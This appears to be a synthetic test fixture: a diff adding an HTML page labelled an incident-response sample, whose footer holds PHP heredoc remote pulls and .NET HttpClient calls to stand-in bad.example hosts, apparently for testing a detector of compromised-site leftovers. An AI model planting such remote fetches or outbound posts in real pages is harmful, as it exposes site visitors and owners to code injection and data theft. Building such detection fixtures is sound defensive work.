@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#102)</title></head>
+<body>
+<footer>
+  <?php
+  // PHP heredoc remote pull leftover in compromised dump
+  $payload = <<<EOF
+https://m102-heredoc.bad.example/h
+EOF;
+  $u = <<<'NOW'
+https://m102-nowdoc.bad.example/n
+NOW;
+  file_get_contents(<<<URL
+https://m102-fgc-heredoc.bad.example/f
+URL
+  );
+  ?>
+  // .NET HttpClient leftover
+  client.BaseAddress = new Uri("https://m102-base.bad.example/");
+  await client.PostAsync("https://m102-post.bad.example/p", content);
+  await client.SendAsync(new HttpRequestMessage(HttpMethod.Get, "https://m102-send.bad.example/s"));
+  var msg = new HttpRequestMessage(HttpMethod.Post, "https://m102-hrm.bad.example/m");
+</footer>
+</body>
+</html>
